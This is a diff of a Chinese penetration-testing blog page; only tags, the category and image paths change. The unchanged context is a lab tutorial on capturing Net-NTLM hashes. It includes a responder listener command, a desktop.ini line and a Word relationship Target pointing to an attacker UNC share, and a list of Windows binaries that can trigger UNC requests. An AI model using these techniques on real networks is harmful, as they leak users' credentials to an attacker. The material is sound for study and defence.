@@ -13,7 +13,7 @@
   <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
 
   
-    <meta name="keywords" content="内网渗透,域渗透,域渗透,NTLM,哈希," />
+    <meta name="keywords" content="域渗透,域渗透," />
   
 
   <script>
@@ -235,8 +235,8 @@
     
       <span>
         分类 : 
-          <a href="/categories/%E5%86%85%E7%BD%91%E6%B8%97%E9%80%8F/">
-            内网渗透
+          <a href="/categories/%E5%9F%9F%E6%B8%97%E9%80%8F/">
+            域渗透
           </a>
       </span>
     
@@ -261,38 +261,38 @@
 <h4 id="1-控制受害者直接访问不存在的主机名"><a href="#1-控制受害者直接访问不存在的主机名" class="headerlink" title="1.控制受害者直接访问不存在的主机名"></a>1.控制受害者直接访问不存在的主机名</h4><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">原理：通过控制受害者主机访问一个不存在的主机名称，使受害者主机与dns服务不能解析该主机名，从而使用netbios协议或者LLMNR协议进行请求。攻击者收到请求后伪装自己是该主机，</span><br><span class="line">并且要求客户端发送Net-ntlm hash进行认证，从而捕捉到Net-ntlm hash</span><br></pre></td></tr></table></figure>
 
 <p>受害者访问不存在主机名：</p>
-<p><img src="/images/notes/081/image-20220722225929000.png" alt="image-20220722225929000"></p>
+<p><img src="/images/notes/079/image-20220722225929000.png" alt="image-20220722225929000"></p>
 <p>kali监听：sudo responder -I eth0 -rPv<br>收到Net-ntlm-hash</p>
-<p><img src="/images/notes/081/image-20220722225929001.png" alt="image-20220722225929001"></p>
+<p><img src="/images/notes/079/image-20220722225929001.png" alt="image-20220722225929001"></p>
 <h4 id="2-打印机漏洞"><a href="#2-打印机漏洞" class="headerlink" title="2. 打印机漏洞"></a>2. 打印机漏洞</h4><h4 id="3、文件夹图标访问"><a href="#3、文件夹图标访问" class="headerlink" title="3、文件夹图标访问"></a>3、文件夹图标访问</h4><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">当windows下的文件夹设置了图标之后，会在文件夹内生成一个desktop.ini 文件，而图标的设置就在desktop.ini 的IconResource设置项中，每当有人访问该文件夹内容时，</span><br><span class="line">都会向该IconResource加载图片配置。</span><br><span class="line"></span><br><span class="line">[.ShellClassInfo]</span><br><span class="line">IconResource=\\192.168.216.128\1,1</span><br></pre></td></tr></table></figure>
 
 <p>desktop.ini属于系统操作文件，默认情况下window不显示操作系统文件，需要在文件夹与搜索显示中设置显示。</p>
-<p><img src="/images/notes/081/image-20220722225929002.png" alt="image-20220722225929002"></p>
+<p><img src="/images/notes/079/image-20220722225929002.png" alt="image-20220722225929002"></p>
 <p>在文件夹的属性中的更改图标，随便设置一个图标都可以生成desktop.ini 文件。</p>
-<p><img src="/images/notes/081/image-20220722225929003.png" alt="image-20220722225929003"></p>
+<p><img src="/images/notes/079/image-20220722225929003.png" alt="image-20220722225929003"></p>
 <p>在desktop的IconResource 指向资源设置为攻击者主机ip，改成UNC 路径。</p>
-<p><img src="/images/notes/081/image-20220722225929004.png" alt="image-20220722225929004"></p>
+<p><img src="/images/notes/079/image-20220722225929004.png" alt="image-20220722225929004"></p>
 <p>攻击者起捕捉Net-ntlm hash 监听：sudo responder -I eth0 -rPv<br>当有用户访问该文件夹时受害者主机就会向指向ip发起UNC资源请求，就会向攻击者主机发起当前用户的Net-ntlm hash。</p>
-<p><img src="/images/notes/081/image-20220722225929005.png" alt="image-20220722225929005"></p>
+<p><img src="/images/notes/079/image-20220722225929005.png" alt="image-20220722225929005"></p>
 <h4 id="同样，在windows10，windows-server-2016-windows-server-2019-上可以通过设置windows账户的头像来指定UNC图片资源为攻击者，在域内可以用普通用户的权限指定一个webadv地址的图片，如果普通用户验证图片通过，那么system用户-域内是机器用户-也会去访问172-16-100-180，并且携带凭据，我们就可以拿到机器用户的Net-NTLM-Hash，这个可以用来提权（来自谢公子）"><a href="#同样，在windows10，windows-server-2016-windows-server-2019-上可以通过设置windows账户的头像来指定UNC图片资源为攻击者，在域内可以用普通用户的权限指定一个webadv地址的图片，如果普通用户验证图片通过，那么system用户-域内是机器用户-也会去访问172-16-100-180，并且携带凭据，我们就可以拿到机器用户的Net-NTLM-Hash，这个可以用来提权（来自谢公子）" class="headerlink" title="同样，在windows10，windows server 2016,windows server 2019 上可以通过设置windows账户的头像来指定UNC图片资源为攻击者，在域内可以用普通用户的权限指定一个webadv地址的图片，如果普通用户验证图片通过，那么system用户(域内是机器用户)也会去访问172.16.100.180，并且携带凭据，我们就可以拿到机器用户的Net-NTLM Hash，这个可以用来提权（来自谢公子）"></a>同样，在windows10，windows server 2016,windows server 2019 上可以通过设置windows账户的头像来指定UNC图片资源为攻击者，在域内可以用普通用户的权限指定一个webadv地址的图片，如果普通用户验证图片通过，那么system用户(域内是机器用户)也会去访问172.16.100.180，并且携带凭据，我们就可以拿到机器用户的Net-NTLM Hash，这个可以用来提权（来自谢公子）</h4><h4 id="还有-scf文件也可以设置NUC资源，同样也可以发起Net-ntlm-hash"><a href="#还有-scf文件也可以设置NUC资源，同样也可以发起Net-ntlm-hash" class="headerlink" title="还有.scf文件也可以设置NUC资源，同样也可以发起Net-ntlm hash"></a>还有.scf文件也可以设置NUC资源，同样也可以发起Net-ntlm hash</h4><h4 id="4、系统命令-访问UNC资源路径获取Net-ntlm-hash"><a href="#4、系统命令-访问UNC资源路径获取Net-ntlm-hash" class="headerlink" title="4、系统命令 访问UNC资源路径获取Net-ntlm hash"></a>4、系统命令 访问UNC资源路径获取Net-ntlm hash</h4><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br></pre></td><td class="code"><pre><span class="line">命令如下：</span><br><span class="line">net.exe use \hostshare</span><br><span class="line">attrib.exe \hostshare</span><br><span class="line">cacls.exe \hostshare</span><br><span class="line">certreq.exe \hostshare #(noisy, pops an error dialog)</span><br><span class="line">certutil.exe \hostshare</span><br><span class="line">cipher.exe \hostshare</span><br><span class="line">ClipUp.exe -l \hostshare</span><br><span class="line">cmdl32.exe \hostshare</span><br><span class="line">cmstp.exe /s \hostshare</span><br><span class="line">colorcpl.exe \hostshare #(noisy, pops an error dialog)</span><br><span class="line">comp.exe /N=0 \hostshare \hostshare</span><br><span class="line">compact.exe \hostshare</span><br><span class="line">control.exe \hostshare</span><br><span class="line">convertvhd.exe -source \hostshare -destination \hostshare</span><br><span class="line">Defrag.exe \hostshare</span><br><span class="line">diskperf.exe \hostshare</span><br><span class="line">dispdiag.exe -out \hostshare</span><br><span class="line">doskey.exe /MACROFILE=\hostshare</span><br><span class="line">esentutl.exe /k \hostshare</span><br><span class="line">expand.exe \hostshare</span><br><span class="line">extrac32.exe \hostshare</span><br><span class="line">FileHistory.exe \hostshare #(noisy, pops a gui)</span><br><span class="line">findstr.exe * \hostshare</span><br><span class="line">fontview.exe \hostshare #(noisy, pops an error dialog)</span><br><span class="line">fvenotify.exe \hostshare #(noisy, pops an access denied error)</span><br><span class="line">FXSCOVER.exe \hostshare #(noisy, pops GUI)</span><br><span class="line">hwrcomp.exe -check \hostshare</span><br><span class="line">hwrreg.exe \hostshare</span><br><span class="line">icacls.exe \hostshare</span><br><span class="line">licensingdiag.exe -cab \hostshare</span><br><span class="line">lodctr.exe \hostshare</span><br><span class="line">lpksetup.exe /p \hostshare /s</span><br><span class="line">makecab.exe \hostshare</span><br><span class="line">msiexec.exe /update \hostshare /quiet</span><br><span class="line">msinfo32.exe \hostshare #(noisy, pops a &quot;cannot open&quot; dialog)</span><br><span class="line">mspaint.exe \hostshare #(noisy, invalid path to png error)</span><br><span class="line">msra.exe /openfile \hostshare #(noisy, error)</span><br><span class="line">mstsc.exe \hostshare #(noisy, error)</span><br><span class="line">netcfg.exe -l \hostshare -c p -i foo</span><br></pre></td></tr></table></figure>
 
 <p>如：<br>在受害者三访问攻击者unc资源<br>net use \192.168.216.128\11</p>
-<p><img src="/images/notes/081/image-20220722225929006.png" alt="image-20220722225929006"></p>
+<p><img src="/images/notes/079/image-20220722225929006.png" alt="image-20220722225929006"></p>
 <p>监听结果：</p>
-<p><img src="/images/notes/081/image-20220722225929007.png" alt="image-20220722225929007"></p>
+<p><img src="/images/notes/079/image-20220722225929007.png" alt="image-20220722225929007"></p>
 <h4 id="5、Office-触发Net-ntlm-hash"><a href="#5、Office-触发Net-ntlm-hash" class="headerlink" title="5、Office 触发Net-ntlm hash"></a>5、Office 触发Net-ntlm hash</h4><h4 id="word-文档可以通过修改插入图片的路径修改为UNC路径，从而使打开的时候触发NUC，向攻击者发送自己的Net-ntlm-hash"><a href="#word-文档可以通过修改插入图片的路径修改为UNC路径，从而使打开的时候触发NUC，向攻击者发送自己的Net-ntlm-hash" class="headerlink" title="word 文档可以通过修改插入图片的路径修改为UNC路径，从而使打开的时候触发NUC，向攻击者发送自己的Net-ntlm hash"></a>word 文档可以通过修改插入图片的路径修改为UNC路径，从而使打开的时候触发NUC，向攻击者发送自己的Net-ntlm hash</h4><p>在word文档中随便插入一张图片</p>
-<p><img src="/images/notes/081/image-20220722225929008.jpg" alt="image-20220722225929008"></p>
+<p><img src="/images/notes/079/image-20220722225929008.jpg" alt="image-20220722225929008"></p>
 <p>使用压缩的方法打开word_rels\目录</p>
-<p><img src="/images/notes/081/image-20220722225929009.png" alt="image-20220722225929009"></p>
+<p><img src="/images/notes/079/image-20220722225929009.png" alt="image-20220722225929009"></p>
 <p>编辑document.xml.rels 文件，在该文件最后的Target设置了图片的相对路径位置</p>
-<p><img src="/images/notes/081/image-20220722225929010.png" alt="image-20220722225929010"></p>
+<p><img src="/images/notes/079/image-20220722225929010.png" alt="image-20220722225929010"></p>
 <p>对Target路径修改为攻击者主机的UNC资源路径，并写上TargetMode 模式，修改保存</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">Target=&quot;\\192.168.216.128\image1.png&quot; TargetMode=&quot;External&quot;</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/081/image-20220722225929011.png" alt="image-20220722225929011"></p>
+<p><img src="/images/notes/079/image-20220722225929011.png" alt="image-20220722225929011"></p>
 <p>当打开该word文档时，会触发请求UNC</p>
-<p><img src="/images/notes/081/image-20220722225929012.png" alt="image-20220722225929012"></p>
-<p><img src="/images/notes/081/image-20220722225929013.png" alt="image-20220722225929013"></p>
+<p><img src="/images/notes/079/image-20220722225929012.png" alt="image-20220722225929012"></p>
+<p><img src="/images/notes/079/image-20220722225929013.png" alt="image-20220722225929013"></p>
 <h4 id="可以构造特定的pdf-文件，让pdf文件请求远程smb资源，使受害者主机向攻击者发送Net-ntlm-hash，从前人的测试来说只有使用Adobe-PDF阅读器阅读恶意的pdf"><a href="#可以构造特定的pdf-文件，让pdf文件请求远程smb资源，使受害者主机向攻击者发送Net-ntlm-hash，从前人的测试来说只有使用Adobe-PDF阅读器阅读恶意的pdf" class="headerlink" title="可以构造特定的pdf 文件，让pdf文件请求远程smb资源，使受害者主机向攻击者发送Net-ntlm hash，从前人的测试来说只有使用Adobe PDF阅读器阅读恶意的pdf"></a>可以构造特定的pdf 文件，让pdf文件请求远程smb资源，使受害者主机向攻击者发送Net-ntlm hash，从前人的测试来说只有使用Adobe PDF阅读器阅读恶意的pdf</h4><h4 id="时才能触发。利用条件有限，此不进行测试。"><a href="#时才能触发。利用条件有限，此不进行测试。" class="headerlink" title="时才能触发。利用条件有限，此不进行测试。"></a>时才能触发。利用条件有限，此不进行测试。</h4><h4 id="其他方法"><a href="#其他方法" class="headerlink" title="其他方法"></a>其他方法</h4><h4 id="此外还有通过WPAD-Web-Proxy-Auto-Discovery-Protocol-Web代理自动发现协议，XSS，SSRF，XXE一些可以远程请求资源的漏洞进行触发。"><a href="#此外还有通过WPAD-Web-Proxy-Auto-Discovery-Protocol-Web代理自动发现协议，XSS，SSRF，XXE一些可以远程请求资源的漏洞进行触发。" class="headerlink" title="此外还有通过WPAD(Web Proxy Auto-Discovery Protocol) Web代理自动发现协议，XSS，SSRF，XXE一些可以远程请求资源的漏洞进行触发。"></a>此外还有通过WPAD(Web Proxy Auto-Discovery Protocol) Web代理自动发现协议，XSS，SSRF，XXE一些可以远程请求资源的漏洞进行触发。</h4>
     </div>
   </div>
@@ -335,18 +335,6 @@
           <span class="span--tag">
             <a href="/tags/%E5%9F%9F%E6%B8%97%E9%80%8F/">
               #域渗透
-            </a>
-          </span>
-          
-          <span class="span--tag">
-            <a href="/tags/NTLM/">
-              #NTLM
-            </a>
-          </span>
-          
-          <span class="span--tag">
-            <a href="/tags/%E5%93%88%E5%B8%8C/">
-              #哈希
             </a>
           </span>
           
